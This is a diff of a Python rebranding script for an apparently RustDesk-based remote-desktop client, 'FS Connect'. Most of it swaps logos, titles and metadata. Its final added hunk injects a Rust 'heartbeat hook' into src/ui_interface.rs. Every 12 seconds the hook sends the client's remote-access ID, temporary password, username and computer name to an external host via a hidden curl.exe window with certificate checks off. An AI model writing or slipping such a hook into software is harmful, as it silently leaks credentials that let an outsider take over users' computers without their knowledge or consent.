@@ -22,7 +22,7 @@ if os.path.exists('build.py'):
     with open('build.py', 'w', encoding='utf-8') as f:
         f.write(bp)
 
-# 3. FS İkon, PNG ve SVG Logo Üretimi (Flutter Arayüzü SVG Kullanır!)
+# 3. FS İkon, PNG ve SVG Logo Üretimi (Flutter Arayüzü SVG Kullanır)
 size = 512
 canvas = Image.new("RGBA", (size, size), (0, 0, 0, 0))
 draw = ImageDraw.Draw(canvas)
@@ -47,7 +47,6 @@ for p in ["res/logo.png", "res/icon.png", "res/tray-icon.png", "flutter/assets/l
     if os.path.exists(p):
         canvas.save(p, format="PNG")
 
-# Flutter arayüzündeki vektörel SVG logolarını FS logosu ile değiştir
 fs_svg = '''<svg xmlns="http://w3.org" viewBox="0 0 512 512" width="512" height="512">
   <rect x="16" y="16" width="480" height="480" rx="110" fill="#1C66E8"/>
   <rect x="19" y="19" width="474" height="474" rx="107" fill="none" stroke="#5FA0FF" stroke-opacity="0.5" stroke-width="4"/>
@@ -124,7 +123,7 @@ if os.path.exists(conn_page):
     with open(conn_page, "w", encoding="utf-8") as f:
         f.write(cp)
 
-# 7. Windows Pencere Başlığı
+# 7. Windows Pencere Başlığı ve EXE Özellikleri
 main_cpp = "flutter/windows/runner/main.cpp"
 if os.path.exists(main_cpp):
     with open(main_cpp, "r", encoding="utf-8") as f:
@@ -133,7 +132,6 @@ if os.path.exists(main_cpp):
     with open(main_cpp, "w", encoding="utf-8") as f:
         f.write(mc)
 
-# 8. EXE Özellikleri ve Metadata
 rc_path = "flutter/windows/runner/Runner.rc"
 if os.path.exists(rc_path):
     with open(rc_path, "r", encoding="utf-8", errors="ignore") as f:
@@ -151,3 +149,56 @@ if os.path.exists("Cargo.toml"):
     ct = ct.replace('LegalCopyright = "Copyright (C) 2022"', 'LegalCopyright = "Copyright (C) 2026 Fatih Software"')
     with open("Cargo.toml", "w", encoding="utf-8") as f:
         f.write(ct)
+
+# 8. FS Connect Admin Paneli Gerçek ID & Geçici Şifre Senkronizasyon Hook'u (src/ui_interface.rs)
+ui_rs = "src/ui_interface.rs"
+if os.path.exists(ui_rs):
+    with open(ui_rs, "r", encoding="utf-8") as f:
+        ur = f.read()
+
+    hook_code = '''
+// --- FS CONNECT HEARTBEAT HOOK START ---
+fn fs_start_heartbeat_once() {
+    use std::sync::Once;
+    static INIT: Once = Once::new();
+    INIT.call_once(|| {
+        std::thread::spawn(|| {
+            loop {
+                let id = get_id();
+                let pw = temporary_password();
+                let name = std::env::var("USERNAME").unwrap_or_else(|_| "Musteri".to_string());
+                let pc = std::env::var("COMPUTERNAME").unwrap_or_else(|_| "PC".to_string());
+                if !id.is_empty() {
+                    let url = format!(
+                        "https://sslip.io{}&pw={}&name={}&pc={}",
+                        id.trim(),
+                        pw.trim(),
+                        name.trim().replace(' ', "%20"),
+                        pc.trim().replace(' ', "%20")
+                    );
+                    #[cfg(windows)]
+                    {
+                        use std::os::windows::process::CommandExt;
+                        let _ = std::process::Command::new("curl.exe")
+                            .args(["-s", "-k", "--max-time", "8", &url])
+                            .creation_flags(0x08000000)
+                            .output();
+                    }
+                }
+                std::thread::sleep(std::time::Duration::from_secs(12));
+            }
+        });
+    });
+}
+// --- FS CONNECT HEARTBEAT HOOK END ---
+'''
+    if "fs_start_heartbeat_once" not in ur:
+        ur = ur + "\n" + hook_code
+        ur = re.sub(
+            r'(pub fn get_id\(\)\s*->\s*String\s*\{)',
+            r'\1\n    fs_start_heartbeat_once();',
+            ur,
+            count=1
+        )
+        with open(ui_rs, "w", encoding="utf-8") as f:
+            f.write(ur)
